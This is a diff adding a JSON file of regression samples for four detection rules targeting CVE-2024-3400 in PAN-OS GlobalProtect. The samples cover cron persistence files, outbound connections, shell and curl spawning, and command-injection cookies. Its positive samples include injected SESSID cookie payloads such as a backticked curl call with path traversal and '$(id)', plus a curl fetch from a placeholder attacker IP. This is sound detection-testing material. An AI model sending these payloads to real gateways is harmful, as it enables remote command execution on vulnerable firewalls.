@@ -1,0 +1,165 @@
+{
+  "schema": 1,
+  "hunt_id": "H-0030",
+  "rules": {
+    "file_event__cve_2024_3400_pan_os_cron_persistence_file_creation.yml": {
+      "rule_sha256": "7880afb467878caa0b02c8d30cf0bc816ff69c7d1f2a7ec6518dd8b09bda613d",
+      "source_reference": "https://security.paloaltonetworks.com/CVE-2024-3400",
+      "review_method": "Offline regression examples from the prior pack plus engineering controls. Independent review pending.",
+      "positive": [
+        {
+          "TargetFilename": "/var/appweb/sslvpndocs/global-protect/portal/images/test.txt"
+        },
+        {
+          "TargetFilename": "/etc/cron.d/gp_update"
+        }
+      ],
+      "benign": [
+        {
+          "TargetFilename": "/var/log/pan/gpsvc.log"
+        },
+        {
+          "TargetFilename": "/tmp/app_config.json"
+        }
+      ],
+      "context_only": [
+        {
+          "TargetFilename": "/etc/cron.d/backup"
+        }
+      ]
+    },
+    "network_connection__pan_os_globalprotect_gateway_process_outbound_https_connecti.yml": {
+      "rule_sha256": "443eead7462aff293705210c29e782599ada1f24d198e39960ff2082a77c2f65",
+      "source_reference": "https://security.paloaltonetworks.com/CVE-2024-3400",
+      "review_method": "Offline regression examples from the prior pack plus engineering controls. Independent review pending.",
+      "positive": [
+        {
+          "Image": "/usr/local/bin/pan_comm",
+          "DestinationIp": "198.51.100.44",
+          "DestinationPort": 443,
+          "Initiated": true
+        },
+        {
+          "Image": "/usr/sbin/nginx",
+          "DestinationIp": "203.0.113.19",
+          "DestinationPort": 443,
+          "Initiated": true
+        },
+        {
+          "Image": "/usr/bin/pan_comm",
+          "DestinationPort": 80,
+          "Initiated": true,
+          "DestinationIp": "192.0.2.1"
+        }
+      ],
+      "benign": [
+        {
+          "Image": "/usr/local/bin/pan_comm",
+          "DestinationIp": "10.1.2.3",
+          "DestinationPort": 443,
+          "Initiated": true
+        },
+        {
+          "Image": "/usr/sbin/nginx",
+          "DestinationIp": "192.168.10.5",
+          "DestinationPort": 443,
+          "Initiated": true
+        },
+        {
+          "Image": "/usr/sbin/nginx",
+          "DestinationIp": "198.51.100.44",
+          "DestinationPort": 80,
+          "Initiated": true
+        }
+      ]
+    },
+    "process_creation__pan_os_globalprotect_gateway_process_spawning_shell_or_curl.yml": {
+      "rule_sha256": "17b6be01653e293dd1b9804b7f47e4d611a29ed282d2aeee5598160a1788696f",
+      "source_reference": "https://security.paloaltonetworks.com/CVE-2024-3400",
+      "review_method": "Offline regression examples from the prior pack plus engineering controls. Independent review pending.",
+      "positive": [
+        {
+          "ParentImage": "/usr/local/bin/pan_comm",
+          "Image": "/bin/sh",
+          "CommandLine": "/bin/sh -c id"
+        },
+        {
+          "ParentImage": "/usr/sbin/httpd",
+          "Image": "/usr/bin/curl",
+          "CommandLine": "curl http://198.51.100.5/s"
+        }
+      ],
+      "benign": [
+        {
+          "ParentImage": "/usr/lib/systemd/systemd",
+          "Image": "/bin/sh",
+          "CommandLine": "/bin/sh /usr/local/sbin/boot.sh"
+        },
+        {
+          "ParentImage": "/usr/local/bin/pan_comm",
+          "Image": "/usr/local/bin/pan_helper",
+          "CommandLine": "pan_helper --status"
+        }
+      ]
+    },
+    "webserver__cve_2024_3400_pan_os_globalprotect_command_injection_attempt.yml": {
+      "rule_sha256": "2a5ef81844d29a4323f3091db2893d00dd14216dcb92cc46a3dd036b4b0ac1c1",
+      "source_reference": "https://security.paloaltonetworks.com/CVE-2024-3400",
+      "review_method": "Offline regression examples from the prior pack plus engineering controls. Independent review pending.",
+      "positive": [
+        {
+          "cs-method": "POST",
+          "cs-uri-stem": "/ssl-vpn/hipreport.esp",
+          "cs-cookie": "SESSID=/../../../opt/panlogs/tmp/device_telemetry/hour/a`curl${IFS}198.51.100.1`"
+        },
+        {
+          "cs-method": "POST",
+          "cs-uri-stem": "/ssl-vpn/hipreport.esp",
+          "cs-cookie": "SESSID=abc$(id)"
+        },
+        {
+          "cs-method": "POST",
+          "cs-uri-stem": "/ssl-vpn/hipreport.esp",
+          "cs-cookie": "lang=en; SESSID=a%60; theme=dark"
+        }
+      ],
+      "benign": [
+        {
+          "cs-method": "POST",
+          "cs-uri-stem": "/ssl-vpn/hipreport.esp",
+          "cs-cookie": "SESSID=a1b2c3d4e5f6"
+        },
+        {
+          "cs-method": "GET",
+          "cs-uri-stem": "/global-protect/login.esp",
+          "cs-cookie": "SESSID=abc$(id)"
+        },
+        {
+          "cs-uri-stem": "/ssl-vpn/hipreport.esp",
+          "cs-method": "POST",
+          "cs-cookie": "session=abc123; lang=en"
+        },
+        {
+          "cs-method": "POST",
+          "cs-uri-stem": "/ssl-vpn/hipreport.esp",
+          "cs-cookie": "SESSID=abc; lang=en"
+        },
+        {
+          "cs-method": "POST",
+          "cs-uri-stem": "/ssl-vpn/hipreport.esp",
+          "cs-cookie": "SESSID=abc; other=%60"
+        },
+        {
+          "cs-method": "POST",
+          "cs-uri-stem": "/ssl-vpn/hipreport.esp",
+          "cs-cookie": "notSESSID=abc%60"
+        },
+        {
+          "cs-method": "POST",
+          "cs-uri-stem": "/ssl-vpn/hipreport.esp",
+          "cs-cookie": "other=abc; SESSID=normal"
+        }
+      ]
+    }
+  }
+}
